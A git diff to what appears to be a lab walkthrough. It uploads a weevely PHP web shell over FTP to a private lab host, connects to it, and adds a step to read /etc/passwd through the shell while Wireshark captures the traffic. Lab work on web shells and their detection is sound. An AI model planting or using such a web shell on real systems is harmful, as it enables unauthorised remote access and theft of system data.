@@ -47,7 +47,9 @@ weevely generate 1Tookie nydia.php
 
 * connect using 
 
-`ftp 10.0.5.25`
+```
+ftp 10.0.5.25
+```
 
 * check working local directory
 
@@ -70,5 +72,8 @@ weevely-fixed http://10.0.5.25/upload/nydia.php 1Tookie
 <img width="570" height="278" alt="image" src="https://github.com/user-attachments/assets/eb8a8346-8b2a-406d-aeb1-5c4ca9665591" />
 
 
+* start a wireshark capture and cat /etc/passwd on weevely
+
+<img width="834" height="512" alt="image" src="https://github.com/user-attachments/assets/f5c7d5ad-3cdd-49d0-8c69-518418c68ae8" />
 
 
